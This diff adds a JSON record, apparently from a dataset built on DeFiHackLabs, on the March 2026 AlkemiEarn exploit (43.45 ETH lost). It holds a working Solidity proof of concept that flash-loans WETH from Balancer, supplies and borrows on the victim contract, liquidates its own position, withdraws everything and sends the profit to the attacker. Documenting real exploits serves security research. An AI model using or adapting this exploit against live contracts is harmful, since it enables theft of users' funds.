@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20260301_alkemiearn",
+  "slug": "alkemiearn_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AlkemiEarn",
+  "attack_date": "2026-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x4822D9172e5b76b9Db37B75f5552F9988F98a888#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 43.45 ETH\n// Attacker : https://etherscan.io/address/0x0ed1c01b8420a965d7bd2374db02896464c91cd7\n// Attack Contract : https://etherscan.io/address/0xE408b52AEfB27A2FB4f1cD760A76DAa4BF23794B\n// Vulnerable Contract : https://etherscan.io/address/0x4822D9172e5b76b9Db37B75f5552F9988F98a888\n// Attack Tx : https://skylens.certik.com/tx/eth/0xa17001eb39f867b8bed850de9107018a2d2503f95f15e4dceb7d68fff5ef6d9d?active_tab=events\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x4822D9172e5b76b9Db37B75f5552F9988F98a888#code\n\n// @Analysis\n// Post-mortem : https://x.com/blockaid_/status/2031351883470676048?s=20\n// Twitter Guy : https://x.com/blockaid_\n\npragma solidity ^0.8.0;\n\ncontract AlkemiEarn_exp is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 24626979 - 1;\n    address attacker = makeAddr(\"attacker\");\n    address victim = 0x4822D9172e5b76b9Db37B75f5552F9988F98a888;\n    IAlkemiEarn victimContract = IAlkemiEarn(victim);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n    }\n\n    function testExploit() public balanceLog2(attacker) {\n        vm.startPrank(attacker);\n        Attacker attacker = new Attacker();\n        attacker.attack();\n        vm.stopPrank();\n\n    }\n}\n\ncontract Attacker {\n\n    IBalancerVault vault = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n    IWETH weth = IWETH(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    address victim = 0x4822D9172e5b76b9Db37B75f5552F9988F98a888;\n    IAlkemiEarn victimContract = IAlkemiEarn(victim);\n    address attacker;\n    address aweth = 0x8125afd067094cD573255f82795339b9fe2A40ab;\n\n\n    function attack() public {\n        attacker = msg.sender;\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(weth);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 51 ether;\n        bytes memory userData = \"\";\n        vault.flashLoan(address(this), tokens, amounts, userData);\n    }\n\n    function receiveFlashLoan(\n        address[] memory tokens,\n        uint256[] memory amounts,\n        uint256[] memory feeAmounts,\n        bytes memory userData\n    ) external {\n        weth.withdraw(amounts[0]);\n        victimContract.supply{value: 50 ether}( aweth, 50 ether);\n        victimContract.borrow(aweth, 39.5 ether);\n        uint256 amount = victimContract.getBorrowBalance(address(this), aweth);\n        console2.log(\"amount: \", amount);\n        console2.log(\"balance of eth: \", address(this).balance);\n        victimContract.liquidateBorrow{value: amount}(address(this), aweth, aweth, amount);\n        victimContract.withdraw(aweth, type(uint256).max);\n        weth.deposit{value: 51 ether}();\n        weth.transfer(address(vault), amounts[0] + feeAmounts[0]);\n        console2.log(\"balance of eth: \", address(this).balance);\n        TransferHelper.safeTransferETH( attacker, address(this).balance);\n    }\n\n    fallback() external payable {}\n}\n\ninterface IAlkemiEarn {\n    function supply(address token, uint256 amount) external payable;\n    function borrow(address token, uint256 amount) external;\n    function getBorrowBalance(address user, address token) external view returns (uint256);\n    function liquidateBorrow(address borrower, address borrow, address collateral, uint256 amountClose) external payable;\n    function withdraw(address token, uint256 amount) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2026-03/AlkemiEarn_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "43.45 ETH",
+    "references": [
+      "https://x.com/blockaid_/status/2031351883470676048?s=20",
+      "https://x.com/blockaid_"
+    ]
+  }
+}
